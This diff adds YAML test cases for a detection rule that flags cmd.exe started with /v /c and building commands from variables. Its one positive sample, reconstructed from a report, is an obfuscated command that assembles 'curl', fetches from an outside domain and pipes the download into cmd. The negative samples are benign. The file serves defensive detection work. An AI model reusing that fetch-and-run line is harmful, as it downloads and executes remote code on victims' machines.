@@ -1,0 +1,41 @@
+evidence:
+  - 'It starts cmd.exe with the options /v and /c'
+  - 'a command can be put together from variables at run time'
+positives:
+  - name: shortcut from the report, simplified
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'cmd.exe /v /c "set a=cu&&set b=rl&&!a!!b! -L "customer-service-id11226.com" | cmd /v"'
+negatives:
+  - name: delayed expansion in a build script
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Tools\build.exe'
+      CommandLine: 'cmd.exe /v /c "set v=1&&echo !v!"'
+  - name: another shell with the same text
+    origin: synthetic
+    event:
+      Image: 'C:\Tools\tcc.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'tcc.exe /v /c "set v=1&&echo !v!"'
+  - name: exclamation mark without delayed expansion
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'cmd.exe /c "C:\Tools\READ ME!.cmd"'
+  - name: shell that stays open
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'cmd.exe /v /k "set v=1&&echo !v!"'
+  - name: delayed expansion without a variable
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'cmd.exe /v /c dir'
